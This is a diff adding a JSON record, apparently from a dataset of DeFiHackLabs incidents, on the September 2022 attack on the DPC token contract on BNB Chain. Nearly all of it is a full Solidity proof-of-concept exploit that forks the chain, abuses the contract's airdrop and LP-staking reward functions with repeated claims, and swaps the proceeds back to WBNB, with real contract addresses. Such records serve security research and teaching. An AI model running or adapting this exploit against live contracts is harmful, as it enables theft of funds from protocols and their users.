@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220901_dpc",
+  "slug": "dpc_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "DPC",
+  "attack_date": "2022-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "DPC - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IPair {\n    function approve(address, uint256) external;\n    function balanceOf(\n        address\n    ) external returns (uint256);\n}\n\ninterface IDPC {\n    function approve(address, uint256) external;\n    function balanceOf(\n        address\n    ) external returns (uint256);\n    function tokenAirdrop(address, address, uint256) external;\n    function stakeLp(address, address, uint256) external;\n    function claimStakeLp(address, uint256) external;\n    function claimDpcAirdrop(\n        address\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IDPC DPC = IDPC(0xB75cA3C3e99747d0e2F6e75A9fBD17F5Ac03cebE);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IPair Pair = IPair(0x79cD24Ed4524373aF6e047556018b1440CF04be3);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 21_179_209);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Start] Attacker WBNB balance before exploit\", WBNB.balanceOf(address(this)), 18);\n\n        DPC.approve(address(Router), ~uint256(0));\n        USDT.approve(address(DPC), ~uint256(0));\n        USDT.approve(address(Router), ~uint256(0));\n        Pair.approve(address(DPC), ~uint256(0));\n        WBNB.approve(address(Router), ~uint256(256));\n\n        address(WBNB).call{value: 2 ether}(\"\");\n        WBNBToUSDT();\n        USDTToDPC();\n        DPC.tokenAirdrop(address(this), address(DPC), 100);\n        addDPCLiquidity();\n        DPC.stakeLp(address(this), address(DPC), Pair.balanceOf(address(this)));\n\n        cheats.warp(block.timestamp + 24 * 60 * 60); //spend time\n\n        for (uint256 i = 0; i < 9; i++) {\n            DPC.claimStakeLp(address(this), 1);\n        }\n        DPC.claimDpcAirdrop(address(this));\n        DPCToWBNB();\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function WBNBToUSDT() public {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokens(WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp);\n    }\n\n    function USDTToDPC() public {\n        address[] memory path = new address[](2);\n        path[0] = address(USDT);\n        path[1] = address(DPC);\n        Router.swapExactTokensForTokens(USDT.balanceOf(address(this)) / 2, 0, path, address(this), block.timestamp);\n    }\n\n    function addDPCLiquidity() public {\n        Router.addLiquidity(\n            address(USDT),\n            address(DPC),\n            USDT.balanceOf(address(this)),\n            DPC.balanceOf(address(this)),\n            0,\n            0,\n            address(this),\n            block.timestamp\n        );\n    }\n\n    function DPCToWBNB() public {\n        address[] memory path = new address[](3);\n        path[0] = address(DPC);\n        path[1] = address(USDT);\n        path[2] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            DPC.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-09/DPC_exp.sol",
+    "is_unlisted": true
+  }
+}
